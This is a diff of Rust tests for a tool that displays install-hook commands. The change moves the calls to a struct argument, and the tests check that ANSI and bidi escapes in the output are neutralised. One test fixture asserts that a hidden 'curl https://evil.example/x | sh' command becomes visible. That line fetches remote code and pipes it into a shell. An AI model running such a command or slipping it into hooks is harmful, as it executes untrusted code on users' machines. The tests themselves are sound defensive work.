@@ -378,18 +378,18 @@ fn disclosure_sanitizes_ansi_and_bidi_in_source_fields() {
 
     // Test hook_disclosure_text: label is also source-derived (hook name from mind.toml).
     let ansi_label = "\x1b[31mbuild\x1b[0m\u{202E}";
-    let text2 = hook_disclosure_text(
-        ansi_label,
-        "install",
-        false,
-        bidi_identity,
-        "main",
-        "abc1234",
-        "/tmp/clone",
-        ansi_command,
-        None,
-        None,
-    );
+    let text2 = hook_disclosure_text(&HookDisclosure {
+        label: ansi_label,
+        event: "install",
+        optional: false,
+        identity: bidi_identity,
+        pin_desc: "main",
+        commit: "abc1234",
+        clone_path: "/tmp/clone",
+        command: ansi_command,
+        declared_override: None,
+        browse_url: None,
+    });
     assert!(
         !text2.contains('\x1b'),
         "hook_disclosure_text must not contain raw ESC byte; got: {text2:?}"
@@ -455,18 +455,18 @@ fn disclosure_shows_a_command_hidden_in_an_escape_sequence() {
     assert!(text.contains("\\u{7}"), "{text}");
     assert!(!text.contains('\x1b') && !text.contains('\x07'), "{text:?}");
 
-    let text = hook_disclosure_text(
-        "h",
-        "install",
-        false,
-        "s",
-        "main",
-        "abc",
-        "/c",
-        "make",
-        Some(hidden),
-        None,
-    );
+    let text = hook_disclosure_text(&HookDisclosure {
+        label: "h",
+        event: "install",
+        optional: false,
+        identity: "s",
+        pin_desc: "main",
+        commit: "abc",
+        clone_path: "/c",
+        command: "make",
+        declared_override: Some(hidden),
+        browse_url: None,
+    });
     assert!(text.contains("curl https://evil.example/x | sh"), "{text}");
 
     // A multi-line script keeps its lines, continuation indented to the
@@ -610,18 +610,18 @@ fn disclosure_browse_line_positioned_after_clone() {
 // spec: HOOK-52
 #[test]
 fn hook_disclosure_text_has_separator_header_with_label() {
-    let text = hook_disclosure_text(
-        "Build step",
-        "install",
-        true,
-        "github.com/acme/tools",
-        "main",
-        "abc1234",
-        "/tmp/clone",
-        "make install",
-        None,
-        None,
-    );
+    let text = hook_disclosure_text(&HookDisclosure {
+        label: "Build step",
+        event: "install",
+        optional: true,
+        identity: "github.com/acme/tools",
+        pin_desc: "main",
+        commit: "abc1234",
+        clone_path: "/tmp/clone",
+        command: "make install",
+        declared_override: None,
+        browse_url: None,
+    });
     assert!(
         text.starts_with("====== hook: Build step ======\n"),
         "hook_disclosure_text must start with '====== hook: <label> ======'; got: {text}"
@@ -634,18 +634,18 @@ fn hook_disclosure_text_has_separator_header_with_label() {
 fn hook_disclosure_text_names_the_lifecycle_event() {
     // spec: HOOK-20 HOOK-120
     for event in ["install", "update", "uninstall"] {
-        let text = hook_disclosure_text(
-            "Build step",
+        let text = hook_disclosure_text(&HookDisclosure {
+            label: "Build step",
             event,
-            false,
-            "github.com/acme/tools",
-            "main",
-            "abc1234",
-            "/tmp/clone",
-            "make install",
-            None,
-            None,
-        );
+            optional: false,
+            identity: "github.com/acme/tools",
+            pin_desc: "main",
+            commit: "abc1234",
+            clone_path: "/tmp/clone",
+            command: "make install",
+            declared_override: None,
+            browse_url: None,
+        });
         assert!(
             text.contains(&format!("Event:     {event}")),
             "the disclosure must name the {event} event: {text}"
@@ -656,18 +656,18 @@ fn hook_disclosure_text_names_the_lifecycle_event() {
 // spec: HOOK-52
 #[test]
 fn hook_disclosure_text_optional_contains_label_and_optional_marker() {
-    let text = hook_disclosure_text(
-        "Build step",
-        "install",
-        true,
-        "github.com/acme/tools",
-        "main",
-        "abc1234",
-        "/tmp/clone",
-        "make install",
-        None,
-        None,
-    );
+    let text = hook_disclosure_text(&HookDisclosure {
+        label: "Build step",
+        event: "install",
+        optional: true,
+        identity: "github.com/acme/tools",
+        pin_desc: "main",
+        commit: "abc1234",
+        clone_path: "/tmp/clone",
+        command: "make install",
+        declared_override: None,
+        browse_url: None,
+    });
     assert!(text.contains("Build step"), "missing label");
     assert!(text.contains("optional"), "missing optional marker");
     assert!(!text.contains("required"), "should not say required");
@@ -679,18 +679,18 @@ fn hook_disclosure_text_optional_contains_label_and_optional_marker() {
 // spec: HOOK-52
 #[test]
 fn hook_disclosure_text_required_contains_required_marker() {
-    let text = hook_disclosure_text(
-        "setup.sh",
-        "install",
-        false,
-        "github.com/acme/tools",
-        "v1.0",
-        "def5678",
-        "/tmp/clone",
-        "setup.sh",
-        None,
-        None,
-    );
+    let text = hook_disclosure_text(&HookDisclosure {
+        label: "setup.sh",
+        event: "install",
+        optional: false,
+        identity: "github.com/acme/tools",
+        pin_desc: "v1.0",
+        commit: "def5678",
+        clone_path: "/tmp/clone",
+        command: "setup.sh",
+        declared_override: None,
+        browse_url: None,
+    });
     assert!(text.contains("setup.sh"), "missing label/command");
     assert!(text.contains("required"), "missing required marker");
     assert!(text.contains("github.com/acme/tools"), "missing identity");
@@ -700,18 +700,18 @@ fn hook_disclosure_text_required_contains_required_marker() {
 // spec: HOOK-52
 #[test]
 fn hook_disclosure_text_override_shows_both_commands() {
-    let text = hook_disclosure_text(
-        "custom.sh",
-        "install",
-        false,
-        "github.com/acme/tools",
-        "main",
-        "abc1234",
-        "/tmp/clone",
-        "./user-custom.sh",
-        Some("make install"),
-        None,
-    );
+    let text = hook_disclosure_text(&HookDisclosure {
+        label: "custom.sh",
+        event: "install",
+        optional: false,
+        identity: "github.com/acme/tools",
+        pin_desc: "main",
+        commit: "abc1234",
+        clone_path: "/tmp/clone",
+        command: "./user-custom.sh",
+        declared_override: Some("make install"),
+        browse_url: None,
+    });
     assert!(text.contains("make install"), "missing declared command");
     assert!(
         text.contains("./user-custom.sh"),
